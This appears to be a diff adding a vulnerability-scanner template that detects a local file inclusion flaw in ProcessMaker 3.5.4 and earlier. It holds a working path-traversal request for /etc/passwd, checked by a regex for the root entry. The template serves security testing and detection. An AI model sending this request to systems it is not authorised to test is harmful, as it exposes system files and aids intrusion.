@@ -1,0 +1,37 @@
+id: processmaker-lfi
+info:
+  name: ProcessMaker <=3.5.4 - Local File Inclusion
+  severity: high
+  tags:
+  - processmaker
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - ProcessMaker
+    - processmaker_login.png
+- raw:
+  - 'GET /../../../..//etc/passwd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
